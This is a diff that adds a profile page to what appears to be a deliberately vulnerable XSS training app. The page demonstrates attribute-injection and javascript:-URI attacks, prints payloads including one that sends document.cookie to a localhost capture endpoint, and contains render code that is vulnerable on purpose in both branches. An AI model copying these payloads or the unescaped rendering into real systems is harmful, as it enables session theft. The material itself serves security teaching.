@@ -1,0 +1,80 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Profile &mdash; Legacy Admin Tool</title>
+  <link rel="stylesheet" href="css/style.css">
+</head>
+<body>
+  <div class="topbar"><a href="index.html">&larr; Legacy Admin Tools</a></div>
+  <div class="wrap">
+    <h1>User profile</h1>
+    <div id="flagbar"></div>
+
+    <div class="box">
+      <h3>Attack #6 &mdash; Attribute-Based XSS</h3>
+      <p class="muted">The display name is written into an <code>&lt;input value="..."&gt;</code> attribute without escaping quotes.</p>
+      <p class="muted">Try setting your display name (on the React app's Profile page) to: <code>" onmouseover="alert(document.cookie)</code></p>
+      <div id="attr-demo"></div>
+    </div>
+
+    <div class="box">
+      <h3>Attack #8 &mdash; JavaScript URI XSS</h3>
+      <p class="muted">The "website" field is rendered straight into an <code>&lt;a href&gt;</code>.</p>
+      <p class="muted">Try setting your website to: <code>javascript:fetch('http://localhost:4000/capture?attack=js_uri_xss&cookie='+document.cookie)</code></p>
+      <div id="href-demo"></div>
+    </div>
+
+    <p class="muted" id="raw"></p>
+  </div>
+
+  <script src="js/jquery-3.6.0.min.js"></script>
+  <script src="js/config.js"></script>
+  <script>
+    var userId = new URLSearchParams(window.location.search).get('id') || '2';
+
+    loadFlags(function (isVulnerable) {
+      $('#flagbar').html(
+        '<div class="flagbar">attribute_xss: ' + (isVulnerable('attribute_xss') ? 'VULNERABLE' : 'fixed') +
+        ' &middot; js_uri_xss: ' + (isVulnerable('js_uri_xss') ? 'VULNERABLE' : 'fixed') + '</div>'
+      );
+
+      $.getJSON(API_BASE + '/api/users/' + encodeURIComponent(userId) + '/public', function (user) {
+        $('#raw').text('Loaded profile for user id ' + user.id + '. displayName and website are raw, unescaped strings from the API.');
+        renderAttributeDemo(user, isVulnerable('attribute_xss'));
+        renderHrefDemo(user, isVulnerable('js_uri_xss'));
+      }).fail(function () {
+        $('#raw').text('Could not load that user. Try profile.html?id=2 (or another seeded user id).');
+      });
+    });
+
+    function renderAttributeDemo(user, vulnerable) {
+      if (vulnerable) {
+        // VULNERABLE: displayName is concatenated straight into the value="" attribute.
+        // A displayName like  "  onmouseover="alert(1)   closes the attribute early and
+        // adds a brand new one.
+        $('#attr-demo').html('<input type="text" value="' + user.displayName + '" readonly>');
+      } else {
+        // TODO(you): fix for Attribute-Based XSS (#6). Use jQuery's .val() (which sets
+        // the DOM property, not a raw attribute string) or an HTML-attribute-encoding
+        // helper, instead of string-concatenating into an attribute. For now this falls
+        // back to the same vulnerable render.
+        $('#attr-demo').html('<input type="text" value="' + user.displayName + '" readonly>');
+      }
+    }
+
+    function renderHrefDemo(user, vulnerable) {
+      var website = user.website || '(no website set)';
+      if (vulnerable) {
+        // VULNERABLE: whatever scheme the user supplied is used verbatim, including javascript:.
+        $('#href-demo').html('<a href="' + website + '">' + website + '</a>');
+      } else {
+        // TODO(you): fix for JavaScript URI XSS (#8). Validate the scheme -- only allow
+        // http:// and https:// -- before ever putting a value into href. Anything else,
+        // render as plain text instead of a link. Still vulnerable for now.
+        $('#href-demo').html('<a href="' + website + '">' + website + '</a>');
+      }
+    }
+  </script>
+</body>
+</html>
